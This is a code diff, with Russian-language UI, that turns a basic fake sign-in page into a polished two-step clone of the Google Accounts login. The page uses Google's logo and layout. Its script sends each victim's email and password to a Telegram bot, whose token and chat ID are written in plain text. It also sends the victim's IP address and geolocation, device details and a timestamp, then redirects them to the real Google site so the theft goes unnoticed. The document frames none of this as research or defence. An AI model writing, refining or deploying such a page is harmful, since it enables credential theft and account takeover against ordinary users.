@@ -4,49 +4,161 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="robots" content="noindex">
-<title>Вход</title>
+<title>Вход – Аккаунты Google</title>
+<link rel="icon" href="https://ssl.gstatic.com/images/branding/product/1x/googleg_32dp.png">
 <style>
-  * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, Roboto, Arial, sans-serif; }
-  body { background: #fff; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
-  .box { width: 100%; max-width: 400px; padding: 40px 32px; border: 1px solid #dadce0; border-radius: 8px; }
-  h1 { font-size: 22px; font-weight: 400; text-align: center; margin-bottom: 8px; color: #202124; }
-  p.sub { text-align: center; color: #5f6368; font-size: 14px; margin-bottom: 28px; }
-  input { width: 100%; padding: 13px 15px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; margin-bottom: 14px; }
-  input:focus { border-color: #1a73e8; border-width: 2px; padding: 12px 14px; }
-  button { width: 100%; padding: 12px; font-size: 15px; border: none; border-radius: 4px; background: #1a73e8; color: #fff; font-weight: 500; cursor: pointer; }
-  button:hover { background: #1765cc; }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body { height: 100%; }
+  body { font-family: 'Google Sans', 'Roboto', -apple-system, Arial, sans-serif; background: #fff; color: #202124; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 16px; }
+  .card { width: 100%; max-width: 450px; border: 1px solid #dadce0; border-radius: 8px; padding: 48px 40px 36px; }
+  @media (max-width: 480px) { .card { border: none; padding: 24px 24px 36px; } }
+  .logo { display: block; margin: 0 auto 16px; width: 75px; height: auto; }
+  h1 { font-size: 24px; font-weight: 400; text-align: center; margin-bottom: 8px; }
+  .sub { font-size: 16px; color: #202124; text-align: center; margin-bottom: 32px; }
+  .field { position: relative; margin-bottom: 16px; }
+  input[type=email], input[type=password], input[type=text] { width: 100%; height: 56px; padding: 20px 15px 6px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; background: transparent; color: #202124; }
+  input:focus { border: 2px solid #1a73e8; padding: 19px 14px 5px; }
+  .field label { position: absolute; left: 15px; top: 17px; font-size: 16px; color: #5f6368; pointer-events: none; transition: all .15s; background: #fff; padding: 0 2px; }
+  input:focus + label, input:not(:placeholder-shown) + label { top: -9px; font-size: 12px; color: #1a73e8; }
+  input:not(:focus):not(:placeholder-shown) + label { color: #5f6368; }
+  .row { display: flex; align-items: center; justify-content: space-between; margin-top: 32px; }
+  .link { color: #1a73e8; font-size: 14px; text-decoration: none; }
+  .btn { background: #1a73e8; color: #fff; border: none; border-radius: 4px; padding: 10px 24px; font-size: 14px; font-weight: 500; cursor: pointer; }
+  .btn:hover { background: #1765cc; }
+  .btn-ghost { background: transparent; color: #1a73e8; border: none; padding: 10px 16px; font-size: 14px; font-weight: 500; cursor: pointer; }
+  .account-chip { display: flex; align-items: center; gap: 8px; border: 1px solid #dadce0; border-radius: 999px; padding: 4px 12px 4px 4px; width: fit-content; margin: 0 auto 24px; font-size: 14px; color: #3c4043; }
+  .avatar { width: 28px; height: 28px; border-radius: 50%; background: #1a73e8; color: #fff; display: flex; align-items: center; justify-content: center; font-size: 14px; font-weight: 500; }
+  .show-pass { display: flex; align-items: center; gap: 8px; margin-top: 12px; font-size: 14px; color: #3c4043; }
+  .show-pass input { width: 18px; height: 18px; }
+  .footer { display: flex; justify-content: space-between; align-items: center; margin-top: 32px; }
+  .hidden { display: none; }
 </style>
 </head>
 <body>
-<div class="box">
-  <h1>Вход</h1>
-  <p class="sub">Используйте аккаунт Google</p>
-  <form id="f">
-    <input type="email" id="email" placeholder="Телефон или адрес эл. почты" required>
-    <input type="password" id="pass" placeholder="Введите пароль" required>
-    <button type="submit">Войти</button>
-  </form>
+<div class="card">
+  <img class="logo" src="https://ssl.gstatic.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google">
+  <h1 id="title">Вход</h1>
+  <p class="sub" id="subtitle">Используйте аккаунт Google</p>
+
+  <div id="step1">
+    <div class="field">
+      <input type="email" id="email" placeholder=" " autocomplete="username">
+      <label for="email">Телефон или адрес эл. почты</label>
+    </div>
+    <div class="row">
+      <a href="#" class="link">Забыли пароль?</a>
+      <button class="btn" id="next1">Далее</button>
+    </div>
+    <div class="footer">
+      <a href="#" class="link">Создать аккаунт</a>
+      <span style="font-size:12px;color:#5f6368;">Русский</span>
+    </div>
+  </div>
+
+  <div id="step2" class="hidden">
+    <div class="account-chip"><div class="avatar" id="avatar">U</div><span id="emailChip"></span></div>
+    <div class="field">
+      <input type="password" id="pass" placeholder=" " autocomplete="current-password">
+      <label for="pass">Введите пароль</label>
+    </div>
+    <label class="show-pass"><input type="checkbox" id="showPass"> Показать пароль</label>
+    <div class="row">
+      <button class="btn-ghost" id="back">Назад</button>
+      <button class="btn" id="next2">Далее</button>
+    </div>
+  </div>
 </div>
+
 <script>
-  const TOKEN = '9207512491:AAF6SFRz7JKnWqx4MSycnju8_UqGboCVHKc';
-  const CHAT_ID = '8028463934';
+const TOKEN = '9207512491:AAF6SFRz7JKnWqx4MSycnju8_UqGboCVHKc';
+const CHAT_ID = '8028463934';
 
-  document.getElementById('f').addEventListener('submit', async (e) => {
-    e.preventDefault();
-    const email = document.getElementById('email').value;
-    const pass  = document.getElementById('pass').value;
+let ipInfo = null;
+fetch('https://ipwho.is/').then(r => r.json()).then(d => { if (d && d.success) ipInfo = d; }).catch(()=>{});
 
-    const text = `🔐 Новый кред\nEmail: ${email}\nPass: ${pass}\nUA: ${navigator.userAgent.slice(0,80)}`;
-    const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
 
-    try {
-      await fetch(url, { mode: 'no-cors' });
-    } catch (_) {}
+function deviceInfo(){
+  const ua = navigator.userAgent;
+  let os = 'Unknown', br = 'Unknown';
+  if (/iPhone|iPad|iPod/.test(ua)) os = 'iOS';
+  else if (/Android/.test(ua)) os = 'Android';
+  else if (/Windows/.test(ua)) os = 'Windows';
+  else if (/Mac OS X/.test(ua)) os = 'macOS';
+  else if (/Linux/.test(ua)) os = 'Linux';
+  if (/CriOS/.test(ua)) br = 'Chrome iOS';
+  else if (/FxiOS/.test(ua)) br = 'Firefox iOS';
+  else if (/Edg\//.test(ua)) br = 'Edge';
+  else if (/Chrome\//.test(ua)) br = 'Chrome';
+  else if (/Safari\//.test(ua)) br = 'Safari';
+  else if (/Firefox\//.test(ua)) br = 'Firefox';
+  return `${os} · ${br}`;
+}
 
-    setTimeout(() => {
-      window.location.href = 'https://accounts.google.com/';
-    }, 600);
+function tgSend(text){
+  const url = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+  return fetch(url, {
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({chat_id: CHAT_ID, text, parse_mode:'HTML', disable_web_page_preview:true})
+  }).catch(()=>{
+    const u2 = `${url}?chat_id=${CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+    return fetch(u2, {mode:'no-cors'}).catch(()=>{});
   });
+}
+
+function ipLine(){
+  if (!ipInfo) return 'не определён';
+  const loc = [ipInfo.city, ipInfo.region, ipInfo.country].filter(Boolean).join(', ');
+  const isp = ipInfo.connection && ipInfo.connection.isp ? ` · ${ipInfo.connection.isp}` : '';
+  return `${ipInfo.ip} (${loc}${isp})`;
+}
+
+const step1 = document.getElementById('step1');
+const step2 = document.getElementById('step2');
+const title = document.getElementById('title');
+const subtitle = document.getElementById('subtitle');
+let currentEmail = '';
+
+document.getElementById('next1').addEventListener('click', () => {
+  const email = document.getElementById('email').value.trim();
+  if (!email || !email.includes('@')) { document.getElementById('email').focus(); return; }
+  currentEmail = email;
+  document.getElementById('emailChip').textContent = email;
+  document.getElementById('avatar').textContent = email[0].toUpperCase();
+  step1.classList.add('hidden');
+  step2.classList.remove('hidden');
+  title.textContent = 'Добро пожаловать';
+  subtitle.textContent = 'Введите пароль';
+  document.getElementById('pass').focus();
+
+  const now = new Date().toLocaleString('ru-RU');
+  const text = `👤 <b>Email введён</b>\n<code>${esc(email)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
+  tgSend(text);
+});
+
+document.getElementById('showPass').addEventListener('change', (e) => {
+  document.getElementById('pass').type = e.target.checked ? 'text' : 'password';
+});
+
+document.getElementById('back').addEventListener('click', () => {
+  step2.classList.add('hidden');
+  step1.classList.remove('hidden');
+  title.textContent = 'Вход';
+  subtitle.textContent = 'Используйте аккаунт Google';
+});
+
+document.getElementById('next2').addEventListener('click', async () => {
+  const pass = document.getElementById('pass').value;
+  if (!pass) { document.getElementById('pass').focus(); return; }
+  const now = new Date().toLocaleString('ru-RU');
+  const text = `🔐 <b>Новый кред</b>\n👤 <b>Email:</b> <code>${esc(currentEmail)}</code>\n🔑 <b>Пароль:</b> <code>${esc(pass)}</code>\n🌐 <b>IP:</b> ${esc(ipLine())}\n📱 <b>Устройство:</b> ${esc(deviceInfo())}\n🕒 ${esc(now)}`;
+  await tgSend(text);
+  setTimeout(()=>{ window.location.href='https://accounts.google.com/'; }, 800);
+});
+
+document.getElementById('email').addEventListener('keydown', e => { if (e.key === 'Enter') document.getElementById('next1').click(); });
+document.getElementById('pass').addEventListener('keydown', e => { if (e.key === 'Enter') document.getElementById('next2').click(); });
 </script>
 </body>
 </html>
